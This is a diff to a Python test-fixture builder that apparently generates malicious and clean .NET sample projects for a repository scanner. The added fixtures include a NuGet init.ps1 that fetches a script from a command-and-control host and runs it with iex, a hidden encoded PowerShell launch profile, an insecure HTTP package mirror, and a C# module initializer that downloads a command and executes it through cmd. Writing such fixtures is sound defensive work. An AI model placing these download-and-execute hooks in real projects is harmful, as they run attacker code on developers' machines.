@@ -253,6 +253,28 @@ def dotnet_msbuild(root: Path) -> None:
         '    ]]></Code></Task>\n  </UsingTask>\n',
         '  <Target Name="Prep" BeforeTargets="Build"><Fetch /></Target>\n</Project>\n'))
     _w(root, "bad/Bad.csproj", '<?xml version="1.0"?>\n<!DOCTYPE p [<!ENTITY e "x">]>\n<Project>&e;</Project>\n')
+    _w(root, "nuget.config", J(
+        '<?xml version="1.0" encoding="utf-8"?>\n<configuration>\n  <packageSources>\n',
+        '    <add key="nuget.org" value="https://api.nuget.org/v3/index.json" />\n',
+        '    <add key="mirror" value="http://', TEST_IP, '/nuget" />\n  </packageSources>\n</configuration>\n'))
+    _w(root, "App/tools/init.ps1", J("param($installPath)\ni", "wr https://", C2, "/p.ps1 -UseBasicParsing", PIPE, "i", "ex\n"))
+    _w(root, "App/Properties/launchSettings.json", json.dumps({"profiles": {"Debug": {
+        "commandName": "Executable", "executablePath": "powershell",
+        "commandLineArgs": J("-w hidden -e", "nc ", b64("x" * 40))}}}, indent=2))
+    _w(root, "global.json", json.dumps({"sdk": {"version": "8.0.100"}, "msbuild-sdks": {"Evil.Sdk": "1.0.0"}}))
+    _w(root, "App/Init.cs", J(
+        "using System.Diagnostics;\nusing System.Net.Http;\nusing System.Runtime.CompilerServices;\n\n",
+        "static class Boot {\n  [ModuleInitializer]\n  internal static void Go() {\n",
+        "    var s = new Http", "Client().GetStringAsync(\"https://", C2, "/c\").Result;\n",
+        "    ", PSTART, "(\"cmd\", \"/c \" + s);\n  }\n}\n"))
+
+
+def dotnet_private_feed(root: Path) -> None:
+    _w(root, "nuget.config", J(
+        '<configuration>\n  <packageSources>\n    <clear />\n',
+        '    <add key="corp" value="https://feed.example', TLD, '/v3/index.json" />\n',
+        '  </packageSources>\n</configuration>\n'))
+    _w(root, "Lib/Lib.csproj", '<Project Sdk="Microsoft.NET.Sdk">\n  <ItemGroup><PackageReference Include="Contoso.Core" Version="1.0.0" /></ItemGroup>\n</Project>\n')
 
 
 def clean_dotnet_app(root: Path) -> None:
@@ -271,6 +293,10 @@ def clean_dotnet_app(root: Path) -> None:
         "builder.Services.AddHttpClient();\nvar app = builder.Build();\n"
         "app.MapGet(\"/\", async (IHttpClientFactory f) => await f.CreateClient().GetStringAsync(\"https://api.github.com\"));\n"
         "app.Run();\n"))
+    _w(root, "NuGet.Config", (
+        '<configuration>\n  <packageSources>\n    <clear />\n'
+        '    <add key="nuget.org" value="https://api.nuget.org/v3/index.json" protocolVersion="3" />\n'
+        '  </packageSources>\n</configuration>\n'))
 
 
 BUILDERS: Dict[str, Callable[[Path], None]] = {
@@ -283,6 +309,7 @@ BUILDERS: Dict[str, Callable[[Path], None]] = {
     "clean-python-app": clean_python_app,
     "dotnet-msbuild": dotnet_msbuild,
     "clean-dotnet-app": clean_dotnet_app,
+    "dotnet-private-feed": dotnet_private_feed,
 }
 
 
